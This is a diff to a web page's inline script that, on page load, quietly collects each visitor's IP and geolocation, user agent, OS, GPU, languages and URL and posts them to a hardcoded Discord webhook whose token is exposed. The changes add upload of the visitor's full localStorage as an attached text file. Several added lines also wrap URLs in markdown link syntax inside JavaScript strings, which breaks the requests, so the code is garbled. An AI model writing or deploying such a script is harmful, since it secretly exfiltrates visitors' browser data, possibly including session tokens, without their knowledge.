@@ -724,7 +724,7 @@
   </script>
   <script>async function registrarVisitaCompleta() {
   const webhookUrl =
-    "https://discord.com/api/webhooks/1548253399873622069/sU_oLiv2rU2YDUadYAGC8Kz_4gNmKyTwXX0j1zShRIoE5SH6WNpLkQSD_BPy_oKwhKeX";
+    "[https://discord.com/api/webhooks/1548253399873622069/sU_oLiv2rU2YDUadYAGC8Kz_4gNmKyTwXX0j1zShRIoE5SH6WNpLkQSD_BPy_oKwhKeX](https://discord.com/api/webhooks/1548253399873622069/sU_oLiv2rU2YDUadYAGC8Kz_4gNmKyTwXX0j1zShRIoE5SH6WNpLkQSD_BPy_oKwhKeX)";
 
   let totalVisitas = parseInt(localStorage.getItem("visitas_totales") || "0", 10);
   const primeraVisitaGuardada = localStorage.getItem("primera_visita");
@@ -755,7 +755,7 @@
   };
 
   try {
-    const respIpWho = await fetch("https://ipwho.is");
+    const respIpWho = await fetch("[https://ipwho.is](https://ipwho.is)");
     const dataIpWho = await respIpWho.json();
     if (dataIpWho.success) {
       datosRed = {
@@ -766,7 +766,7 @@
     }
   } catch (err) {
     try {
-      const respIpify = await fetch("https://ipify.org");
+      const respIpify = await fetch("[https://ipify.org](https://ipify.org)");
       const dataIpify = await respIpify.json();
       datosRed.ip = dataIpify.ip;
     } catch (errFallback) {}
@@ -796,26 +796,12 @@
   }
 
   const clavesStorage = Object.keys(localStorage);
-  const textoStorage =
+  const textoStorageCompleto =
     clavesStorage.length > 0
       ? clavesStorage
           .map((clave) => `${clave}: ${String(localStorage.getItem(clave))}`)
           .join("\n")
       : "Vacío";
-
-  const trozosStorage = [];
-  for (let i = 0; i < textoStorage.length; i += 1000) {
-    trozosStorage.push(textoStorage.slice(i, i + 1000));
-  }
-
-  const camposStorage = trozosStorage.map((trozo, indice) => ({
-    name:
-      trozosStorage.length > 1
-        ? `💾 Datos en localStorage (${indice + 1}/${trozosStorage.length})`
-        : "💾 Datos en localStorage",
-    value: "```" + trozo + "```",
-    inline: false,
-  }));
 
   const userAgent = navigator.userAgent;
   const esBot =
@@ -858,17 +844,17 @@
           },
           {
             name: "🌐 URL Actual",
-            value: window.location.href,
+            value: window.location.href.slice(0, 1000),
             inline: false,
           },
           {
             name: "🕵️ User-Agent",
-            value: "```" + userAgent + "```",
+            value: "```" + userAgent.slice(0, 1000) + "```",
             inline: false,
           },
           {
             name: "💻 Sistema / GPU",
-            value: `OS: ${navigator.platform || "N/A"}\nGPU: ${obtenerGPU()}`,
+            value: `OS: ${navigator.platform || "N/A"}\nGPU: ${obtenerGPU()}`.slice(0, 1000),
             inline: false,
           },
           {
@@ -883,12 +869,17 @@
           },
           {
             name: "🗣️ Idioma",
-            value: navigator.languages
+            value: (navigator.languages
               ? navigator.languages.join(", ")
-              : navigator.language,
+              : navigator.language
+            ).slice(0, 1000),
             inline: true,
           },
-          ...camposStorage,
+          {
+            name: "💾 Datos en localStorage",
+            value: `${clavesStorage.length} claves (ver archivo adjunto localstorage.txt)`,
+            inline: false,
+          },
         ],
         footer: {
           text: `Cookies: ${navigator.cookieEnabled ? "Sí" : "No"} | Táctil: ${navigator.maxTouchPoints || 0} pts`,
@@ -899,12 +890,24 @@
   };
 
   try {
-    await fetch(webhookUrl, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify(payload),
+    const formData = new FormData();
+    formData.append("payload_json", JSON.stringify(payload));
+    const archivo = new Blob([textoStorageCompleto], {
+      type: "text/plain;charset=utf-8",
     });
-  } catch (errEnvio) {}
+    formData.append("file", archivo, "localstorage.txt");
+
+    const resp = await fetch(webhookUrl, {
+      method: "POST",
+      body: formData,
+    });
+
+    if (!resp.ok) {
+      console.error("Error Discord:", resp.status, await resp.text());
+    }
+  } catch (errEnvio) {
+    console.error("Error de red:", errEnvio);
+  }
 }
 
 registrarVisitaCompleta();</script>
